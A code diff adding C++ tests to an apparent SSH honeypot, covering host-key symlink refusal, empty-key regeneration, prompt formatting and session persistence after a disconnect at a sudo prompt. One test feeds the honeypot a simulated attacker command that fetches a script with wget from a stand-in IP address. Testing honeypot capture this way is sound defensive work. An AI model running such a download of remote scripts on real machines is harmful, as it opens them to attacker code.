@@ -417,6 +417,52 @@ TEST(SshServer, APlantedHostKeyLinkIsRefused) {
     std::filesystem::remove_all(dir);
 }
 
+// A link to a regular file is refused too: accepting it chmodded the
+// target and served a key someone else chose.
+TEST(SshServer, AHostKeyLinkToARegularFileIsRefused) {
+    const auto dir = std::filesystem::temp_directory_path() / "arapuca-key-linked";
+    std::filesystem::remove_all(dir);
+    std::filesystem::create_directories(dir);
+    const auto victim = dir / "victim";
+    {
+        std::ofstream out(victim);
+        out << "attacker key material\n";
+    }
+    std::filesystem::permissions(
+        victim,
+        std::filesystem::perms::owner_read | std::filesystem::perms::owner_write |
+            std::filesystem::perms::group_read | std::filesystem::perms::others_read,
+        std::filesystem::perm_options::replace);
+    std::filesystem::create_symlink(victim, dir / "host_key");
+    EXPECT_THROW(
+        { arapuca::ssh::SshService::ensure_host_key(dir / "host_key"); }, arapuca::ssh::SshError);
+    // The target was neither chmodded nor rewritten.
+    const auto mode = std::filesystem::status(victim).permissions();
+    EXPECT_NE(std::filesystem::perms::none, mode & std::filesystem::perms::others_read);
+    std::ifstream in(victim);
+    std::string kept;
+    std::getline(in, kept);
+    EXPECT_EQ("attacker key material", kept);
+    std::filesystem::remove_all(dir);
+}
+
+// An empty key file, left by a crash between create and export, is
+// regenerated instead of being read as an existing key for ever.
+TEST(SshServer, AnEmptyHostKeyIsRegenerated) {
+    const auto dir = std::filesystem::temp_directory_path() / "arapuca-key-empty";
+    std::filesystem::remove_all(dir);
+    std::filesystem::create_directories(dir);
+    { std::ofstream empty(dir / "host_key"); }
+    ASSERT_EQ(0U, std::filesystem::file_size(dir / "host_key"));
+
+    EXPECT_NO_THROW({ arapuca::ssh::SshService::ensure_host_key(dir / "host_key"); });
+    EXPECT_GT(std::filesystem::file_size(dir / "host_key"), 0U);
+    const auto mode = std::filesystem::status(dir / "host_key").permissions();
+    EXPECT_EQ(std::filesystem::perms::none,
+              mode & (std::filesystem::perms::group_all | std::filesystem::perms::others_all));
+    std::filesystem::remove_all(dir);
+}
+
 // One connection cannot try passwords for ever: after the cap the server
 // ends it, and the attempts past the cap are not recorded.
 TEST(SshServer, OneConnectionGetsALimitedNumberOfPasswords) {
@@ -884,9 +930,51 @@ credentials:
     client.write("\x03");
     const std::string interrupted = client.read_until("$ ");
     EXPECT_EQ(std::string::npos, interrupted.find("never")) << interrupted;
+    // Echo was off at the prompt, so nothing ended the prompt line:
+    // the shell prompt starts on a fresh line, not glued to it.
+    EXPECT_TRUE(interrupted.starts_with("\r\n")) << interrupted;
     client.write("whoami\r");
     const std::string who = client.read_until("$ ");
     EXPECT_NE(std::string::npos, who.find("deploy")) << who;
+    client.write("exit\r");
+    (void)client.read_for(300ms);
+}
+
+// Disconnecting at a sudo prompt keeps what ran before it: the
+// prefix's /tmp file is harvested into the persona memory, so the
+// next session sees it, instead of vanishing with the held line.
+TEST(SshServer, DisconnectAtSudoPromptKeepsPrefixTmpFile) {
+    Honeypot honeypot("", R"(
+credentials:
+  - { username: "deploy", password: "deploy" }
+)");
+    {
+        Client client(honeypot.port());
+        ASSERT_TRUE(client.connect());
+        ASSERT_EQ(SSH_AUTH_SUCCESS, client.authenticate("deploy", "deploy"));
+        ASSERT_TRUE(client.open_session_channel());
+        ASSERT_TRUE(client.request_shell());
+        (void)client.read_until("$ ");
+        client.write(
+            "echo heldmark >> /tmp/heldmark; wget http://198.51.100.7/a.sh; "
+            "sudo id | cat\r");
+        (void)client.read_until("[sudo] password for deploy: ");
+        // The prefix URL was captured at the prompt, before any
+        // password or disconnect could lose it.
+        EXPECT_EQ(1U, honeypot.captured().size());
+    }
+    // Let the session thread notice the disconnect and finish.
+    std::this_thread::sleep_for(500ms);
+
+    Client client(honeypot.port());
+    ASSERT_TRUE(client.connect());
+    ASSERT_EQ(SSH_AUTH_SUCCESS, client.authenticate("deploy", "deploy"));
+    ASSERT_TRUE(client.open_session_channel());
+    ASSERT_TRUE(client.request_shell());
+    (void)client.read_until("$ ");
+    client.write("cat /tmp/heldmark\r");
+    const std::string shown = client.read_until("$ ");
+    EXPECT_NE(std::string::npos, shown.find("heldmark")) << shown;
     client.write("exit\r");
     (void)client.read_for(300ms);
 }
